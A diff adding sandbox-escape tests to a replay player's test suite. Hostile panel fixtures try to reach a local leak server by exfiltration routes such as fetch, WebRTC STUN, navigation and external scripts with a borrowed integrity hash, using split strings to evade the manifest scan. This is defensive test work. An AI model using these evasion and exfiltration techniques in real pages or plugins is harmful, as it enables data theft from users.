@@ -19,12 +19,16 @@
 //   - an unknown event type is marked and announced, and the replay still
 //     plays. That is the forward-compatibility rule from `src/replay/schema.ts`
 //     under test rather than asserted in a comment.
+//   - a manifest panel runs in a sandboxed frame under a nonce policy, renders
+//     over the real log, seeks the player through the channel, and cannot reach
+//     the network by any of the spellings the manifest scan misses.
 //   - the network / WS / console / coverage panels mount inside the built file,
 //     correlate the log, resolve against the playhead, and render a redacted
 //     field as the marker instead of as a blank or the raw object.
 
 import { it, expect, beforeAll, afterAll } from "vitest";
 import { spawn, type ChildProcess } from "node:child_process";
+import { createSocket as createDatagram } from "node:dgram";
 import { createServer as createSocket } from "node:net";
 import { createServer as createHttp, type Server } from "node:http";
 import { mkdtempSync, rmSync } from "node:fs";
@@ -33,7 +37,7 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { pathToFileURL } from "node:url";
 import type { AddressInfo } from "node:net";
-import { chromium, type BrowserContext, type Browser } from "playwright-core";
+import { chromium, type BrowserContext, type Browser, type Page } from "playwright-core";
 
 import { createServer } from "../../src/server.js";
 import { attachDomCapture, type DomCaptureHandle } from "../../src/replay/dom-capture.js";
@@ -56,7 +60,13 @@ import {
 } from "../../src/replay/sources.js";
 import { DEFAULT_DROPPED_HEADERS, Redactor, ROOT_PATH } from "../../src/replay/redact.js";
 import { SecretRegistry } from "../../src/util/secrets.js";
-import { buildPlayerHtml, packPlayerHtml } from "../../scripts/build-replay-player.js";
+import {
+  buildPlayerHtml,
+  loadPanelDirectory,
+  packPlayerHtml,
+  PANELS_DIR,
+} from "../../scripts/build-replay-player.js";
+import { parsePanelManifest, type PanelManifest } from "../../src/replay/panel-manifest.js";
 import { waitFor } from "./fixture.js";
 import { engineGate, gatedDescribe } from "./keystone-gate.js";
 
@@ -86,6 +96,163 @@ interface Fixture {
   url: string;
   close: () => Promise<void>;
 }
+
+/** A server that nothing but a leaking panel would ever contact. It counts what
+ *  reaches it three ways, because a request is only one way out of a page: HTTP
+ *  requests, TCP connections (a preconnect opens one and sends no request) and
+ *  UDP datagrams (WebRTC's STUN binding requests). */
+interface LeakEvent {
+  kind: "http-request" | "http-connection" | "tcp-connection" | "udp-datagram";
+  method?: string;
+  path?: string;
+  /** The remote port: which client socket it was, so two events can be told apart. */
+  source: number | undefined;
+  /** What the request says about itself, enough to tell a frame navigation from
+   *  a script fetch. */
+  detail?: string;
+}
+
+interface LeakServer {
+  /** Every event in order. `log.length` is the mark a case takes before it runs. */
+  log: LeakEvent[];
+  url: string;
+  udpPort: number;
+  /** A TCP listener that never speaks HTTP: a connection to it is a preconnect. */
+  tcpPort: number;
+  tcpConnections: number;
+  requests: number;
+  /** The path of every HTTP request, in order. */
+  paths: string[];
+  connections: number;
+  datagrams: number;
+  close: () => Promise<void>;
+}
+
+async function startLeakServer(): Promise<LeakServer> {
+  const leak: LeakServer = {
+    log: [],
+    url: "",
+    udpPort: 0,
+    tcpPort: 0,
+    tcpConnections: 0,
+    requests: 0,
+    paths: [],
+    connections: 0,
+    datagrams: 0,
+    close: () => Promise.resolve(),
+  };
+  const http: Server = createHttp((req, res) => {
+    leak.requests += 1;
+    leak.paths.push(req.url ?? "");
+    const header = (name: string): string => String(req.headers[name] ?? "-");
+    leak.log.push({
+      kind: "http-request",
+      method: req.method ?? "?",
+      path: req.url ?? "",
+      source: req.socket.remotePort,
+      detail: `dest=${header("sec-fetch-dest")} mode=${header("sec-fetch-mode")} referer=${header("referer")}`,
+    });
+    res.writeHead(204);
+    res.end();
+  });
+  http.on("connection", (socket) => {
+    leak.connections += 1;
+    leak.log.push({ kind: "http-connection", source: socket.remotePort });
+  });
+  await new Promise<void>((resolve) => http.listen(0, "127.0.0.1", resolve));
+  const tcp = createSocket((socket) => {
+    leak.tcpConnections += 1;
+    leak.log.push({ kind: "tcp-connection", source: socket.remotePort });
+    socket.on("error", () => undefined);
+  });
+  await new Promise<void>((resolve) => tcp.listen(0, "127.0.0.1", resolve));
+  leak.tcpPort = (tcp.address() as AddressInfo).port;
+  const udp = createDatagram("udp4");
+  udp.on("message", (_msg, rinfo) => {
+    leak.datagrams += 1;
+    leak.log.push({ kind: "udp-datagram", source: rinfo.port });
+  });
+  await new Promise<void>((resolve) => udp.bind(0, "127.0.0.1", resolve));
+  leak.url = `http://127.0.0.1:${(http.address() as AddressInfo).port}`;
+  leak.udpPort = udp.address().port;
+  leak.close = async () => {
+    udp.close();
+    tcp.close();
+    await new Promise<void>((resolve) => {
+      http.closeAllConnections();
+      http.close(() => resolve());
+    });
+  };
+  return leak;
+}
+
+const leakTotal = (): number => leak.log.length;
+
+/** True when something reached the leak server within `ms`, false when the
+ *  window passed with nothing. A wait on the log, not a sleep: it returns as
+ *  soon as a leak shows up and is the settle window for a case that expects
+ *  none. */
+async function leakedWithin(ms: number, since: number): Promise<boolean> {
+  try {
+    await waitFor(() => leakTotal() > since, {
+      timeoutMs: ms,
+      intervalMs: 50,
+      what: "a request, connection or datagram on the leak server",
+    });
+    return true;
+  } catch {
+    return false;
+  }
+}
+
+/** The leak log as one line per event, for an assertion message. */
+function describeLeaks(since: number): string[] {
+  return leak.log
+    .slice(since)
+    .map(
+      (e) =>
+        `${e.kind}${e.method ? ` ${e.method}` : ""}${e.path ? ` ${e.path}` : ""} from :${e.source ?? "?"}${e.detail ? ` (${e.detail})` : ""}`,
+    );
+}
+
+/** A mark to count from. It waits for the leak server to go quiet first, so
+ *  traffic that an earlier case or an earlier page left in flight (a late STUN
+ *  retry, a socket closing) is not counted against this one. What arrived
+ *  while waiting is printed, so a leftover shows in the output. */
+async function quietMark(quietMs = 1000): Promise<number> {
+  const start = leak.log.length;
+  let length = start;
+  let changed = Date.now();
+  await waitFor(
+    () => {
+      if (leak.log.length !== length) {
+        length = leak.log.length;
+        changed = Date.now();
+      }
+      return Date.now() - changed >= quietMs;
+    },
+    { timeoutMs: 15_000, intervalMs: 100, what: "the leak server to go quiet" },
+  ).catch(() => undefined);
+  if (leak.log.length > start) {
+    console.log(`leak server: late traffic before this case:\n${describeLeaks(start).join("\n")}`);
+  }
+  return leak.log.length;
+}
+
+/** Wait out the settle window, then require an empty log. The diff shows every
+ *  event (kind, method, path, source port, fetch destination), so a failure in
+ *  CI names what reached the server. */
+async function expectNoLeak(since: number, ms = LEAK_SETTLE_MS): Promise<void> {
+  await leakedWithin(ms, since);
+  expect(describeLeaks(since), "events on the leak server").toEqual([]);
+}
+
+/** The leak window for a case that expects no leak. Long enough for a blocked
+ *  navigation or a preconnect hint to have gone out if it was going to. */
+const LEAK_SETTLE_MS = 3000;
+
+/** A navigation request, if one was allowed, leaves within milliseconds. */
+const NAV_SETTLE_MS = 2000;
 
 async function startFixture(): Promise<Fixture> {
   const server: Server = createHttp((_req, res) => {
@@ -146,6 +313,7 @@ const chromePath = chromeGate.path;
 const describePlayer = gatedDescribe(chromeGate);
 
 let fixture: Fixture;
+let leak: LeakServer;
 let chrome: ChildProcess;
 let endpoint: string;
 let workspace: string;
@@ -167,6 +335,7 @@ beforeAll(async () => {
     "read,navigation,action,human,byob-attach,eval,self-approval,file-io";
 
   fixture = await startFixture();
+  leak = await startLeakServer();
   if (!chromeGate.run) return;
 
   profileDir = mkdtempSync(join(tmpdir(), "browx-replay-player-profile-"));
@@ -201,6 +370,7 @@ afterAll(async () => {
     await exited;
   }
   await fixture?.close();
+  await leak?.close();
   for (const [k, v] of Object.entries(savedEnv)) {
     if (v === undefined) delete process.env[k];
     else process.env[k] = v;
@@ -339,7 +509,9 @@ async function captureSession(): Promise<Captured> {
 
   /** One browxai tool call, both halves of its timeline entry recorded. */
   const step = async (tool: string, args: Record<string, unknown>): Promise<{ ok?: boolean }> => {
-    log.append(actionCallEvent(ctx, { tool, args }));
+    // The target an element panel reads: the selector the agent acted on.
+    const target = typeof args.selector === "string" ? { selector: args.selector } : undefined;
+    log.append(actionCallEvent(ctx, { tool, args, ...(target ? { target } : {}) }));
     const outcome = await call<{ ok?: boolean; failure?: Record<string, unknown> }>(tool, args);
     log.append(resultEvent(ctx, tool, outcome));
     expectedSteps.push({ tool, ok: outcome.ok === true });
@@ -431,9 +603,28 @@ async function captureSession(): Promise<Captured> {
 }
 
 /** Build the real single-file player and embed the artifact in it. */
-async function packPlayer(artifactPath: string, name: string): Promise<string> {
-  const shell = await buildPlayerHtml();
+async function packPlayer(
+  artifactPath: string,
+  name: string,
+  extraPanels: readonly PanelManifest[] = [],
+  options: { stripTrustedTypes?: boolean } = {},
+): Promise<string> {
+  let shell = await buildPlayerHtml({ extraPanels });
   expect(shell).not.toContain("__BROWX_");
+  if (options.stripTrustedTypes) {
+    // A test-only copy of the player whose panel policy has no Trusted Types
+    // directives, so the runtime's own guards are the only layer left. The
+    // shipped player is untouched. The directives are string literals in the
+    // bundle, so a bundle that no longer contains them fails here loudly.
+    const stripped = shell
+      .replace(/require-trusted-types-for 'script'/g, "form-action 'none'")
+      .replace(/trusted-types 'none'/g, "form-action 'none'");
+    expect(stripped).not.toBe(shell);
+    expect(stripped).not.toContain("trusted-types");
+    shell = stripped;
+  } else {
+    expect(shell).toContain("require-trusted-types-for 'script'");
+  }
   // Self-contained is the product constraint, so it is asserted rather than
   // assumed. Markup only: inlined script bodies are full of `src=` in string
   // literals, and a substring match over the whole file would fail on those
@@ -448,6 +639,361 @@ async function packPlayer(artifactPath: string, name: string): Promise<string> {
   const out = join(workspace, name);
   await writeFile(out, packed, "utf8");
   return pathToFileURL(out).href;
+}
+
+/** The packed player in a page of its own, driven through Playwright. A manifest
+ *  panel runs in a sandboxed frame with an opaque origin, which `eval_js` from
+ *  the player page cannot reach and a frame locator can.
+ *
+ *  The page lives in a fresh browser context. The default context still carries
+ *  the init script the capture half installed, and that script keeps recording
+ *  every page and frame opened in it, including the replay frame and the panel
+ *  frames, which is not what a reviewer's browser does. */
+async function openPlayerPage(url: string): Promise<{ page: Page; done: () => Promise<void> }> {
+  const browser = await chromium.connectOverCDP(endpoint);
+  const context = await browser.newContext();
+  const page = await context.newPage();
+  await page.goto(url);
+  await page.waitForSelector('body[data-player-state="ready"]', { timeout: 30_000 });
+  return {
+    page,
+    done: async () => {
+      await context.close().catch(() => undefined);
+      await browser.close().catch(() => undefined);
+    },
+  };
+}
+
+/** The player asks before it runs a panel that is not part of browxai. Approve
+ *  the next `count` questions. */
+async function approvePanels(page: Page, count: number): Promise<void> {
+  for (let i = 0; i < count; i++) {
+    await page.locator("dialog.panel-consent[open] .panel-consent-run").click({ timeout: 30_000 });
+  }
+}
+
+function panelFrom(id: string, script: string): PanelManifest {
+  const parsed = parsePanelManifest({
+    manifestVersion: 1,
+    id,
+    title: id,
+    version: "1.0.0",
+    author: "keystone",
+    data: { eventTypes: ["console/message"], minTier: "actions" },
+    extensionPoints: ["list"],
+    entry: { script },
+  });
+  if (!parsed.ok) {
+    throw new Error(`the ${id} fixture must pass the manifest scan: ${parsed.errors.join("; ")}`);
+  }
+  return parsed.manifest;
+}
+
+/** A URL spelled so the manifest scan, which matches plain `http://`, does not
+ *  see it. The panel joins the pieces at run time, which is what a hostile
+ *  panel does. */
+const hostile = (url: string): string => `['ht', 'tp://${new URL(url).host}'].join('')`;
+
+/** What a panel without an error path of its own does to report: it throws the
+ *  tally, and the player shows the message in the panel's tab. */
+const REPORT = "Promise.reject(new Error(JSON.stringify(out)));";
+
+/** Tries every route to the leak server that a script can build from strings.
+ *  Reports what each attempt did once all of them settled. */
+function channelsPanel(): PanelManifest {
+  return panelFrom(
+    "channels",
+    `registerPanel({ mount() {
+    const target = ${hostile(leak.url)} + '/channels';
+    const out = {};
+    const attempt = (name, run) => new Promise((resolve) => {
+      try { run((v) => { out[name] = v; resolve(); }); } catch (e) { out[name] = 'blocked'; resolve(); }
+    });
+    const construct = (name, ...args) => (done) => { new window[name](...args); done('constructed'); };
+    const jobs = [
+      attempt('fetch', (done) => window['fe' + 'tch'](target).then(() => done('LOADED'), () => done('blocked'))),
+      attempt('xhr', (done) => {
+        const x = new window['XMLHttp' + 'Request']();
+        x.onerror = () => done('blocked');
+        x.onload = () => done('LOADED');
+        x.open('GET', target);
+        x.send();
+      }),
+      attempt('eval', (done) => { (0, eval)('1 + 1'); done('ran'); }),
+      attempt('function', (done) => { new Function('return 1')(); done('ran'); }),
+      attempt('image', (done) => {
+        const i = new Image();
+        i.onerror = () => done('blocked');
+        i.onload = () => done('LOADED');
+        i.src = target;
+      }),
+      attempt('beacon', (done) => { done(navigator['send' + 'Beacon'](target, 'x') ? 'queued' : 'blocked'); }),
+      attempt('webrtc', (done) => {
+        const pc = new window['RTC' + 'PeerConnection']({ iceServers: [{ urls: 'stu' + 'n:127.0.0.1:${leak.udpPort}' }] });
+        pc.createDataChannel('x');
+        pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => done('constructed'), () => done('constructed'));
+      }),
+      attempt('webrtcPrefixed', construct('webkitRTC' + 'PeerConnection')),
+      attempt('websocket', construct('Web' + 'Socket', target.replace('ht' + 'tp', 'w' + 's'))),
+      attempt('eventsource', construct('Event' + 'Source', target)),
+      attempt('worker', construct('Wor' + 'ker', 'x.js')),
+      attempt('linkElement', (done) => { document.createElement('link'); done('created'); }),
+      attempt('iframeElement', (done) => { document.createElement('iframe'); done('created'); }),
+    ];
+    Promise.all(jobs).then(() => { ${REPORT} });
+  } });`,
+  );
+}
+
+/** Tries to put a script on the page by reusing whatever a nonce policy would
+ *  have handed it. With hash sources there is no nonce to find, and a script
+ *  that is not one of the two the player wrote is not allowed to run. */
+function injectPanel(): PanelManifest {
+  return panelFrom(
+    "inject",
+    `const current = document.currentScript;
+  registerPanel({ mount() {
+    const out = {};
+    const seen = (current && current.nonce) || (document.querySelector('script[nonce]') || {}).nonce || '';
+    out.nonceSeen = seen ? 'present' : 'empty';
+    const run = (name, build) => new Promise((resolve) => {
+      window.__injected = false;
+      try {
+        const s = document.createElement('script');
+        build(s, (v) => { out[name] = v; resolve(); });
+        document.head.appendChild(s);
+        if (!s.src) { out[name] = window.__injected ? 'RAN' : 'blocked'; resolve(); }
+      } catch (e) { out[name] = 'blocked'; resolve(); }
+    });
+    Promise.all([
+      run('withNonce', (s) => { if (seen) s.setAttribute('nonce', seen); s.textContent = 'window.__injected = true'; }),
+      run('withoutNonce', (s) => { s.textContent = 'window.__injected = true'; }),
+      run('dataUrl', (s, done) => {
+        s.src = 'data:text/javascript,window.__injected%3Dtrue';
+        s.onerror = () => done('blocked');
+        s.onload = () => done(window.__injected ? 'RAN' : 'loaded');
+      }),
+    ]).then(() => { ${REPORT} });
+  } });`,
+  );
+}
+
+/** Adds a preconnect and a dns-prefetch to the leak server through markup. This
+ *  is a documented limit, not a guarantee. In Chromium, Trusted Types makes the
+ *  string-to-markup sink throw, so nothing is inserted. In an engine that does
+ *  not enforce them the runtime has frozen the same sinks, and as a last line
+ *  removes a link after insertion, which is too late for a browser that starts
+ *  the hint on insertion. */
+function preconnectPanel(): PanelManifest {
+  return panelFrom(
+    "preconnect",
+    `registerPanel({ mount() {
+    const target = ['ht', 'tp://127.0.0.1:${leak.tcpPort}'].join('');
+    const out = {};
+    try { document.createElement('link'); out.createElement = 'created'; } catch (e) { out.createElement = 'blocked'; }
+    try {
+      document.body.insertAdjacentHTML('beforeend',
+        '<link rel="preconnect" href="' + target + '"><link rel="dns-prefetch" href="' + target + '">');
+      out.markup = 'inserted';
+    } catch (e) { out.markup = 'blocked'; }
+    Promise.resolve().then(() => {
+      out.linksLeft = String(document.querySelectorAll('link').length);
+      ${REPORT}
+    });
+  } });`,
+  );
+}
+
+/** Every spelling of an element the runtime refuses to create, plus a check that
+ *  no realm with an unhardened RTCPeerConnection came out of any of them. */
+function guardsPanel(): PanelManifest {
+  return panelFrom(
+    "guards",
+    `registerPanel({ mount() {
+    const out = {};
+    const HTML = 'http://www.w3.org/1999/xhtml';
+    const made = [];
+    const step = (name, fn) => {
+      try {
+        const node = fn();
+        if (node && node.localName) made.push(node);
+        out[name] = node && node.localName ? 'created' : 'attempted';
+      } catch (e) { out[name] = 'blocked'; }
+    };
+    step('plain', () => document.createElement('iframe'));
+    step('upper', () => document.createElement('IFRAME'));
+    step('options', () => document.createElement('iframe', {}));
+    step('prefixed', () => document.createElementNS(HTML, 'h:iframe'));
+    step('link', () => document.createElement('link'));
+    step('linkNS', () => document.createElementNS(HTML, 'link'));
+    step('object', () => document.createElement('object'));
+    step('embed', () => document.createElement('embed'));
+    step('base', () => document.createElement('base'));
+    step('inTemplate', () => document.createElement('template').content.appendChild(document.createElement('iframe')));
+    step('inShadow', () => {
+      const host = document.createElement('div');
+      const root = host.attachShadow({ mode: 'open' });
+      document.body.appendChild(host);
+      return root.appendChild(document.createElement('iframe'));
+    });
+    step('inShadowViaNS', () => {
+      const root = document.createElement('div').attachShadow({ mode: 'open' });
+      return root.appendChild(document.createElementNS(HTML, 'h:link'));
+    });
+    step('div', () => document.createElement('div'));
+    step('rtc', () => new window['RTC' + 'PeerConnection']());
+    out.realms = String(made.filter((n) => n.localName === 'iframe' || n.contentWindow).length);
+    ${REPORT}
+  } });`,
+  );
+}
+
+/** The ways a panel with no error path can try to move its frame or open a
+ *  window. Each is its own case, so a failure names the form. The http target is
+ *  the leak server, and the data: and blob: documents would fetch from it if
+ *  they ever loaded. */
+const NAVIGATION_FORMS = [
+  ["http-href", "location.href set to an http URL"],
+  ["http-replace", "location.replace to an http URL"],
+  ["data", "location.href set to a data: document that fetches"],
+  ["blob", "location.href set to a blob: document that fetches"],
+  ["meta-refresh", "a meta refresh element"],
+  ["top", "top.location set to an http URL"],
+  ["open", "window.open to an http URL"],
+  ["anchor", "an anchor with an http href, clicked"],
+] as const;
+
+/** The forms whose refused navigation still opens a connection to the host. */
+const HOST_NAME_LEAK_FORMS: ReadonlySet<string> = new Set(["http-href", "http-replace"]);
+
+function navigationPanel(id: (typeof NAVIGATION_FORMS)[number][0]): PanelManifest {
+  const target = `const target = ${hostile(leak.url)} + '/nav-${id}';`;
+  const doc = `const doc = '<scr' + 'ipt>' + 'fe' + 'tch(' + JSON.stringify(target) + ')' + '</scr' + 'ipt>';`;
+  const body: Record<(typeof NAVIGATION_FORMS)[number][0], string> = {
+    "http-href": "location.href = target;",
+    "http-replace": "location.replace(target);",
+    data: `${doc} location.href = 'data:text/html,' + encodeURIComponent(doc);`,
+    blob: `${doc} location.href = URL.createObjectURL(new Blob([doc], { type: 'text/html' }));`,
+    "meta-refresh": `try {
+      const m = document.createElement('meta');
+      m.setAttribute('http-equiv', 'refresh');
+      m.setAttribute('content', '0;url=' + target);
+      document.head.appendChild(m);
+    } catch (e) {}`,
+    top: "try { top.location.href = target; } catch (e) {}",
+    open: "try { window.open(target); } catch (e) {}",
+    anchor: `try {
+      const a = document.createElement('a');
+      a.href = target;
+      document.body.appendChild(a);
+      a.click();
+    } catch (e) {}
+    try {
+      const b = document.createElement('a');
+      b.setAttribute('href', target);
+      document.body.appendChild(b);
+      b.click();
+    } catch (e) {}`,
+  };
+  return panelFrom(`nav-${id}`, `registerPanel({ mount() { ${target} ${body[id]} } });`);
+}
+
+/** One script run in two places. In the sandboxed panel frame every step must be
+ *  refused. In a plain page with no policy and no hardening, the same steps must
+ *  each reach the leak server, which is what makes a zero in the frame mean the
+ *  frame held. The script steps are the attack on hash sources: an external
+ *  script whose `integrity` is a hash the panel read out of its own policy,
+ *  with the data to send in the URL, set by every route a script has. */
+function probeScript(): string {
+  const http = hostile(leak.url);
+  return `registerPanel({ mount() {
+    const out = {};
+    const H = ${http};
+    const T = ['ht', 'tp://127.0.0.1:${leak.tcpPort}'].join('');
+    const step = (name, fn) => { try { fn(); out[name] = 'attempted'; } catch (e) { out[name] = 'blocked'; } };
+    const meta = document.querySelector('meta[http-equiv]');
+    const found = meta && /'sha256-([A-Za-z0-9+/=]+)'/.exec(meta.content);
+    const integrity = 'sha256-' + (found ? found[1] : 'A'.repeat(43) + '=');
+    const external = (name) => H + '/probe-script-' + name + '?data=secret';
+    const tag = (name) => '<scr' + 'ipt src="' + external(name) + '" integrity="' + integrity + '"></scr' + 'ipt>';
+    step('fetch', () => { window['fe' + 'tch'](H + '/probe-fetch').catch(() => {}); });
+    step('preconnect', () => {
+      const l = document.createElement('link');
+      l.rel = 'preconnect';
+      l.href = T;
+      document.head.appendChild(l);
+    });
+    step('webrtc', () => {
+      const pc = new window['RTC' + 'PeerConnection']({ iceServers: [{ urls: 'stu' + 'n:127.0.0.1:${leak.udpPort}' }] });
+      pc.createDataChannel('x');
+      pc.createOffer().then((o) => pc.setLocalDescription(o)).catch(() => {});
+    });
+    step('scriptCreate', () => {
+      const s = document.createElement('script');
+      s.src = external('create');
+      s.integrity = integrity;
+      document.head.appendChild(s);
+    });
+    step('scriptAttribute', () => {
+      const s = document.createElement('script');
+      s.setAttribute('src', external('attribute'));
+      s.setAttribute('integrity', integrity);
+      document.head.appendChild(s);
+    });
+    step('scriptAttributeNS', () => {
+      const s = document.createElement('script');
+      s.setAttributeNS(null, 'src', external('attributens'));
+      s.setAttributeNS(null, 'integrity', integrity);
+      document.head.appendChild(s);
+    });
+    step('scriptNamedItem', () => {
+      const s = document.createElement('script');
+      const src = document.createAttribute('src');
+      src.value = external('nameditem');
+      s.attributes.setNamedItem(src);
+      const sum = document.createAttribute('integrity');
+      sum.value = integrity;
+      s.attributes.setNamedItem(sum);
+      document.head.appendChild(s);
+    });
+    step('scriptToggle', () => {
+      const s = document.createElement('script');
+      s.toggleAttribute('src', true);
+      s.toggleAttribute('integrity', true);
+      document.head.appendChild(s);
+    });
+    step('scriptParseImport', () => {
+      const parsed = Document.parseHTMLUnsafe
+        ? Document.parseHTMLUnsafe(tag('parse'))
+        : new DOMParser().parseFromString(tag('parse'), 'text/html');
+      document.head.appendChild(document.importNode(parsed.querySelector('script'), true));
+    });
+    step('scriptMarkup', () => { document.body.innerHTML = tag('markup'); });
+    setTimeout(() => {
+      step('scriptWrite', () => { document.write(tag('write')); });
+      Promise.reject(new Error(JSON.stringify(out)));
+    }, 500);
+  } });`;
+}
+
+/** The probe in a bare page: no policy, no runtime, `registerPanel` shimmed. */
+async function writeHarness(name: string, script: string): Promise<string> {
+  const html = [
+    '<!doctype html><meta charset="utf-8">',
+    "<script>window.registerPanel = function (d) { d.mount(document.body, {}); };</script>",
+    `<script>${script}</script>`,
+  ].join("\n");
+  const out = join(workspace, name);
+  await writeFile(out, html, "utf8");
+  return pathToFileURL(out).href;
+}
+
+/** The tally a reporting panel threw, read out of its tab. */
+async function tallyOf(page: Page, id: string): Promise<Record<string, string>> {
+  await page.click(`.panel-tab[data-panel-id="${id}"]`);
+  await page.waitForSelector(`section[data-panel-id="${id}"][data-failed]`, { timeout: 30_000 });
+  const text = await page.locator(`.panel-${id} .panel-empty-hint`).textContent();
+  return JSON.parse(text ?? "{}") as Record<string, string>;
 }
 
 describePlayer("replay player keystone — capture with browxai, review with browxai", () => {
@@ -616,7 +1162,7 @@ describePlayer("replay player keystone — capture with browxai, review with bro
         const tabs = await call<{ ok: boolean }>("verify_count", {
           session: "panels",
           selector: "#panel-tabs .panel-tab",
-          n: 4,
+          n: 5,
         });
         expect(tabs.ok).toBe(true);
 
@@ -1109,6 +1655,497 @@ describePlayer("replay player keystone — capture with browxai, review with bro
         }
       } finally {
         await server.shutdown().catch(() => undefined);
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+  it(
+    "runs the element panel in a sandboxed frame over the real log, and a row click seeks the player",
+    async () => {
+      const { page, done } = await openPlayerPage(playerUrl);
+      try {
+        await page.click('.panel-tab[data-panel-id="element-targets"]');
+        const frameSelector = 'iframe[data-panel-frame="element-targets"]';
+        expect(await page.locator(frameSelector).getAttribute("sandbox")).toBe("allow-scripts");
+        // The log reaches the frame over the channel, never through its markup.
+        expect(await page.locator(frameSelector).getAttribute("srcdoc")).not.toContain(SECRET);
+
+        const rows = page.frameLocator(frameSelector).locator(".target-row");
+        await waitFor(async () => (await rows.count()) === 4, {
+          timeoutMs: 20_000,
+          what: "element panel rows",
+        });
+        expect(await rows.locator(".target-what").allTextContents()).toEqual([
+          '[data-testid="task-input"]',
+          '[data-testid="save-btn"]',
+          '[data-testid="saved-state"]',
+          '[data-testid="saved-state"]',
+        ]);
+
+        const at = await rows.nth(1).getAttribute("data-t");
+        await rows.nth(1).click();
+        await waitFor(
+          async () =>
+            (await page.evaluate(() => document.getElementById("clock")?.dataset.t)) === at,
+          { timeoutMs: 10_000, what: "the player playhead to follow the panel click" },
+        );
+        // The player told the frame where the playhead went, and the row at it is marked.
+        await waitFor(async () => (await rows.nth(1).getAttribute("aria-current")) === "true", {
+          timeoutMs: 10_000,
+          what: "the playhead marker in the panel",
+        });
+        expect(await page.frameLocator(frameSelector).locator(".details").textContent()).toContain(
+          '[data-testid="save-btn"]',
+        );
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "counts what reaches the leak server: requests, connections and datagrams",
+    async () => {
+      // The leak server counts what node itself sends it by HTTP, TCP and UDP.
+      // That proves the counters work. It says nothing about what Chromium
+      // sends: whether a preconnect or a STUN probe from a browser reaches
+      // loopback in CI is recorded by the bare-page case below, not assumed.
+      const before = { r: leak.requests, c: leak.connections, d: leak.datagrams };
+      await fetch(`${leak.url}/control`);
+      expect(leak.requests).toBe(before.r + 1);
+      expect(leak.connections).toBeGreaterThan(before.c);
+      const udp = createDatagram("udp4");
+      await new Promise<void>((resolve) =>
+        udp.send("x", leak.udpPort, "127.0.0.1", () => resolve()),
+      );
+      udp.close();
+      await waitFor(() => leak.datagrams > before.d, { what: "the control datagram" });
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "reaches the leak server over HTTP and with an external script from a page with no policy and no hardening",
+    async () => {
+      // The positive control for the hardened cases below: the same probe, in a
+      // bare page. What a bare page demonstrably does in CI is asserted: the
+      // fetch and an external script reach the server over HTTP. A TCP
+      // preconnect and a UDP STUN probe to loopback depend on the browser, and
+      // headless Chromium in CI does not always send them, so they are recorded
+      // in the output and not asserted. For those two channels a zero in the
+      // hardened frame proves nothing here, and the proof is the refusal.
+      const url = await writeHarness("probe-harness.html", probeScript());
+      const mark = await quietMark();
+      const browser = await chromium.connectOverCDP(endpoint);
+      const context = await browser.newContext();
+      try {
+        const page = await context.newPage();
+        await page.goto(url);
+        const seen = (): string[] => leak.log.slice(mark).map((e) => e.path ?? e.kind);
+        const has = (prefix: string): boolean => seen().some((x) => x.startsWith(prefix));
+        await waitFor(() => has("/probe-fetch") && has("/probe-script-create"), {
+          timeoutMs: 20_000,
+          what: "the fetch and an external script to reach the leak server",
+        });
+        const channels = {
+          fetch: () => has("/probe-fetch"),
+          scriptCreate: () => has("/probe-script-create"),
+          scriptAttribute: () => has("/probe-script-attribute"),
+          scriptAttributeNS: () => has("/probe-script-attributens"),
+          scriptNamedItem: () => has("/probe-script-nameditem"),
+          scriptWrite: () => has("/probe-script-write"),
+          tcpPreconnect: () => leak.log.slice(mark).some((e) => e.kind === "tcp-connection"),
+          udpStun: () => leak.log.slice(mark).some((e) => e.kind === "udp-datagram"),
+        };
+        // A bounded wait for the slower channels, then report each one.
+        await waitFor(() => Object.values(channels).every((moved) => moved()), {
+          timeoutMs: 6_000,
+          what: "every channel",
+        }).catch(() => undefined);
+        const report = Object.fromEntries(
+          Object.entries(channels).map(([k, moved]) => [k, moved()]),
+        );
+        console.log(`probe control in a bare page, per channel: ${JSON.stringify(report)}`);
+        console.log(`probe control leak log:\n${describeLeaks(mark).join("\n")}`);
+      } finally {
+        await context.close().catch(() => undefined);
+        await browser.close().catch(() => undefined);
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  /** Run the probe panel in the sandboxed frame and check every form of the
+   *  attack against the leak server, one form at a time. */
+  async function runProbe(file: string, options: { stripTrustedTypes?: boolean }): Promise<void> {
+    const url = await packPlayer(
+      captured.artifactPath,
+      file,
+      [panelFrom("probe", probeScript())],
+      options,
+    );
+    const since = await quietMark();
+    const pathsBefore = leak.paths.length;
+    const { page, done } = await openPlayerPage(url);
+    try {
+      await approvePanels(page, 1);
+      const outcome = await tallyOf(page, "probe");
+      const forms = [
+        "scriptCreate",
+        "scriptAttribute",
+        "scriptAttributeNS",
+        "scriptNamedItem",
+        "scriptToggle",
+        "scriptParseImport",
+        "scriptMarkup",
+        "scriptWrite",
+      ];
+      for (const name of ["preconnect", "webrtc", ...forms]) {
+        expect(outcome[name], name).toBe("blocked");
+      }
+      await expectNoLeak(since);
+      // The leak server counted nothing for any form, by name.
+      const seen = leak.paths.slice(pathsBefore);
+      for (const form of [
+        "create",
+        "attribute",
+        "attributens",
+        "nameditem",
+        "parse",
+        "markup",
+        "write",
+      ]) {
+        expect(
+          seen.filter((path) => path.startsWith(`/probe-script-${form}`)),
+          form,
+        ).toEqual([]);
+      }
+      expect(seen).toEqual([]);
+    } finally {
+      await done();
+    }
+  }
+
+  it(
+    "refuses an external script that borrows its own policy hash as integrity, by every route",
+    async () => {
+      // Without a nonce, a CSP3 hash source can authorize an external script
+      // whose integrity matches, and the request leaves before the check fails.
+      // The panel sets src and integrity by property, setAttribute,
+      // setAttributeNS, a created Attr in the attribute map, toggleAttribute, a
+      // parsed copy imported into the document, innerHTML and document.write,
+      // with the data in the query string. Trusted Types are on here, which is
+      // the primary control in Chromium.
+      await runProbe("probe-panel.html", {});
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "refuses the same attacks with Trusted Types stripped from the policy, on the runtime guards alone",
+    async () => {
+      // The fallback layer, proven on its own. The player copy under test has
+      // no Trusted Types directives in its panel policy. The shipped player is
+      // never built this way.
+      await runProbe("probe-panel-no-tt.html", { stripTrustedTypes: true });
+    },
